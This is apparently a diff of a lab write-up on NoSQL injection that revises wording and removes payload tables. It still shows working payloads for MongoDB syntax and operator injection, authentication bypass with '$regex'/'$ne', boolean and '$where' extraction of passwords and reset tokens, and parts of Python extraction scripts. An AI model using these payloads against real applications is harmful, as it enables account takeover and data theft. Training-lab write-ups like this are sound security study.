@@ -6,11 +6,11 @@
 
 ## Concept
 
-NoSQL injection is a vulnerability that occurs when an application places user input into a NoSQL query, such as MongoDB, without proper handling — or accepts JSON objects where a plain value was expected. An attacker can break out of the query string or inject query operators to read data the application was not supposed to show.
+NoSQL injection is a vulnerability that occurs when an application places user input into a NoSQL query, such as MongoDB, without proper handling. It can also accept JSON objects where a plain value was expected. An attacker can break out of the query string or inject query operators to read data the application was not supposed to show.
 
 - **Syntax injection:** a `'` breaks out of the MongoDB query string. URL-encode `+` as `%2b` so it is not turned into a space. Boolean tests with `&&`/`||` confirm the injection.
 - **Operator injection:** JSON bodies accept operators such as `$ne`, `$regex`, and `$where` where scalar values are expected.
-- **Extraction:** boolean oracle (length, then character-by-character) for syntax injection; `$regex` anchors or `$where` field enumeration for operator injection.
+- **Extraction:** boolean oracle (length, then character-by-character) for syntax injection.`$regex` anchors or `$where` field enumeration for operator injection.
 - **Prevention:** parameterized/typed queries, reject operator objects in user input, schema validation. Never build queries by string concatenation.
 
 ---
@@ -23,26 +23,16 @@ NoSQL injection is a vulnerability that occurs when an application places user i
 1. Open the lab and select the **Gifts** category.
 2. Send `/filter?category=Gifts` to **Repeater**.
 3. `category=Gifts'` → error response.
-4. `category=Gifts'+'` → still error; URL-encode as `category=Gifts'%2b'` → normal page.
+4. `category=Gifts'+'` → still error. URL-encode as `category=Gifts'%2b'` → normal page.
 5. `category=Gifts' && 0 && 'x` (false) then `category=Gifts' && 1 && 'x` (true).
 6. Override the filter with `category=Gifts'||1||'`.
-7. All products (including unreleased) are displayed — lab solved.
+7. All products (including unreleased) are displayed.
 
 **Why it worked:** A `'` breaks the MongoDB query string. With `+` URL-encoded as `%2b`, the condition `'||1||'` is always true, so the category filter is overridden and unreleased products are shown.
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `category=Gifts'` | Error response |
-| 2 | `category=Gifts'%2b'` | Normal page |
-| 3 | `category=Gifts' && 0 && 'x` | False condition |
-| 4 | `category=Gifts' && 1 && 'x` | True condition |
-| 5 | `category=Gifts'||1||'` | All products displayed |
-
 **Screenshots:**
 
-![Not solved](images/01-detecting-nosql-injection/01-open.png)
+![Lab open](images/01-detecting-nosql-injection/01-open.png)
 
 ![Shop — Gifts category filter](images/01-detecting-nosql-injection/02-open-gift-parameter.png)
 
@@ -66,7 +56,7 @@ NoSQL injection is a vulnerability that occurs when an application places user i
 
 ![Burp — copy response URL to browser](images/01-detecting-nosql-injection/12-copy-response-url.png)
 
-![Lab solved — all products displayed](images/01-detecting-nosql-injection/13-solved.png)
+![all products displayed](images/01-detecting-nosql-injection/13-completed.png)
 
 </details>
 
@@ -82,21 +72,13 @@ NoSQL injection is a vulnerability that occurs when an application places user i
 3. Inject operators: `{"username":{"$regex":"w"},"password":{"$ne":""}}` → `Location: /my-account?id=wiener`.
 4. Target admin: `{"username":{"$regex":"ad"},"password":{"$ne":""}}`.
 5. Right-click response → **Show response in browser**.
-6. Logged in as `administrator` — lab solved.
+6. Logged in as `administrator`.
 
 **Why it worked:** The JSON login body accepts operator objects instead of plain strings: `$regex` matches a username prefix and `$ne` matches any password value, so authentication succeeds without knowing the password.
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `{"username":"wiener","password":"peter"}` | Login as wiener |
-| 2 | `{"username":{"$regex":"w"},"password":{"$ne":""}}` | `Location: /my-account?id=wiener` |
-| 3 | `{"username":{"$regex":"ad"},"password":{"$ne":""}}` | `Location: /my-account?id=administrator` |
-
 **Screenshots:**
 
-![Not solved](images/02-exploiting-nosql-operator-injection-bypass-authentication/01-open.png)
+![Lab open](images/02-exploiting-nosql-operator-injection-bypass-authentication/01-open.png)
 
 ![My Account — logged in as wiener](images/02-exploiting-nosql-operator-injection-bypass-authentication/02-login-as-wiener.png)
 
@@ -114,7 +96,7 @@ NoSQL injection is a vulnerability that occurs when an application places user i
 
 ![Burp — show response in browser](images/02-exploiting-nosql-operator-injection-bypass-authentication/09-open-response-in-browser.png)
 
-![Lab solved — logged in as administrator](images/02-exploiting-nosql-operator-injection-bypass-authentication/10-solved-admin-login.png)
+![logged in as administrator](images/02-exploiting-nosql-operator-injection-bypass-authentication/10-completed-admin-login.png)
 
 </details>
 
@@ -127,11 +109,11 @@ NoSQL injection is a vulnerability that occurs when an application places user i
 
 1. Log in as `wiener:peter`, open **My account**, send the user lookup to **Repeater**.
 2. Set `user=administrator` to see the leaked role.
-3. `user=administrator'` → error; `user=administrator'%2b'` → normal.
+3. `user=administrator'` → error.`user=administrator'%2b'` → normal.
 4. Length: `user=administrator'+%26%26+this.password.length+>+1+||+'a'%3d%3d'b` (true), `>+8` (false) → length 8.
 5. Chars: `user=administrator'+%26%26+this.password[0]%3d%3d'w+||+'a'%3d%3d'b` → `w`, then `[1]=l`, `[2]=n`, `[3]=p`, `[4]=q`, `[5]=p`, `[6]=h`, `[7]=m`.
 6. Password = `wlnpqphm`.
-7. Log in as `administrator` — lab solved.
+7. Log in as `administrator`.
 
 **Why it worked:** The lookup response changes depending on a true/false JavaScript condition (`this.password[N]=='x'`), giving a boolean oracle to extract the password length first, then each character.
 
@@ -198,19 +180,9 @@ if __name__ == "__main__":
     extract_password()
 ```
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `user=administrator` | Leaked role |
-| 2 | `user=administrator'` | Error |
-| 3 | `user=administrator'%2b'` | Normal response |
-| 4 | `user=administrator' && this.password.length > 1 || 'a'=='b` | True → length > 1 |
-| 5 | `user=administrator' && this.password[0]=='w' || 'a'=='b` | First char `w` |
-
 **Screenshots:**
 
-![Not solved](images/03-exploiting-nosql-injection-extract-data/01-open.png)
+![Lab open](images/03-exploiting-nosql-injection-extract-data/01-open.png)
 
 ![My Account — logged in as wiener](images/03-exploiting-nosql-injection-extract-data/02-login-wiener-my-account.png)
 
@@ -254,7 +226,7 @@ if __name__ == "__main__":
 
 ![Login — as administrator](images/03-exploiting-nosql-injection-extract-data/22-login-as-administrator.png)
 
-![Lab solved — logged in as administrator](images/03-exploiting-nosql-injection-extract-data/23-solved-administrator.png)
+![logged in as administrator](images/03-exploiting-nosql-injection-extract-data/23-completed-administrator.png)
 
 </details>
 
@@ -265,12 +237,12 @@ if __name__ == "__main__":
 
 **What I did:**
 
-1. Send the `carlos` login to **Repeater**; body `{"username":"carlos","password":{"$ne":"test"},"$where":"0"}` → `Invalid username or password`.
+1. Send the `carlos` login to **Repeater**. Body `{"username":"carlos","password":{"$ne":"test"},"$where":"0"}` → `Invalid username or password`.
 2. `$where":"1"` → account locked (injection works).
 3. Enumerate keys with `Object.keys(this)[N].match(...)` → `_id`, `username`, `password`, `email`, `changePwd`.
 4. Brute-force the token: `this.changePwd.match('^.{N}a.*')` → `changePwd = c878182c04b6387f`.
 5. Open `/forgot-password?changePwd=c878182c04b6387f`, set a new password.
-6. Log in as `carlos` — lab solved.
+6. Log in as `carlos`.
 
 **Why it worked:** `$where` executes JavaScript for each document. `Object.keys(this)` reveals hidden fields such as `changePwd`, and boolean matching extracts the reset token character by character.
 
@@ -381,18 +353,9 @@ for pos in range(length):
 print(f"\n{FIELD} = {val}")
 ```
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `{"$where":"0"}` | `Invalid username or password` |
-| 2 | `{"$where":"1"}` | Account locked |
-| 3 | `Object.keys(this)[N].match(...)` | `_id`, `username`, `password`, `email`, `changePwd` |
-| 4 | `this.changePwd.match('^...c878182c04b6387f.*')` | Token extracted |
-
 **Screenshots:**
 
-![Not solved](images/04-exploiting-nosql-operator-injection-unknown-fields/01-open.png)
+![Lab open](images/04-exploiting-nosql-operator-injection-unknown-fields/01-open.png)
 
 ![Burp — send carlos login to Repeater](images/04-exploiting-nosql-operator-injection-unknown-fields/02-send-login-carlos-repeater.png)
 
@@ -412,7 +375,7 @@ print(f"\n{FIELD} = {val}")
 
 ![Login — carlos with new password](images/04-exploiting-nosql-operator-injection-unknown-fields/10-login-carlos-new-password.png)
 
-![Lab solved — logged in as carlos](images/04-exploiting-nosql-operator-injection-unknown-fields/11-solved-carlos.png)
+![logged in as carlos](images/04-exploiting-nosql-operator-injection-unknown-fields/11-completed-carlos.png)
 
 </details>
 
@@ -423,15 +386,9 @@ print(f"\n{FIELD} = {val}")
 
 **What I did:**
 
-Time-based NoSQL injection — the server does not return visible differences, so a delay (e.g. `$where` with `sleep`) confirms injection through response time.
+1. Send `$where` with a sleep/delay → response delayed (~5s observed), confirming injection through timing alone.
 
 **Why it worked:** when neither content nor status codes change, response time still encodes the boolean answer.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `$where` with sleep/delay | Response delayed |
 
 **Screenshots:**
 
